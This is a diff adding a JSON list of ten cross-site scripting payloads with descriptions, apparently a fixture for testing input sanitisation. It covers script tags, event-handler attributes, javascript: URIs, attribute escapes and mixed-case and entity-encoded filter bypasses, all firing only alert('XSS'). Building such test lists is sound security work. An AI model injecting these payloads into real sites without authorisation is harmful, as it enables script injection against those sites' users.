@@ -1,0 +1,12 @@
+[
+  { "payload": "<script>alert('XSS')</script>",                 "description": "Basic script tag" },
+  { "payload": "<img src=x onerror=alert('XSS')>",             "description": "Image onerror" },
+  { "payload": "<svg onload=alert('XSS')>",                    "description": "SVG onload" },
+  { "payload": "javascript:alert('XSS')",                      "description": "JavaScript URI" },
+  { "payload": "\"><script>alert('XSS')</script>",             "description": "Attribute escape" },
+  { "payload": "'><script>alert('XSS')</script>",              "description": "Single-quote attribute escape" },
+  { "payload": "<body onload=alert('XSS')>",                   "description": "Body onload" },
+  { "payload": "<iframe src=javascript:alert('XSS')>",         "description": "iframe JS URI" },
+  { "payload": "<ScRiPt>alert('XSS')</ScRiPt>",               "description": "Mixed-case bypass" },
+  { "payload": "&#x3C;script&#x3E;alert('XSS')&#x3C;/script&#x3E;", "description": "HTML entity encoded" }
+]
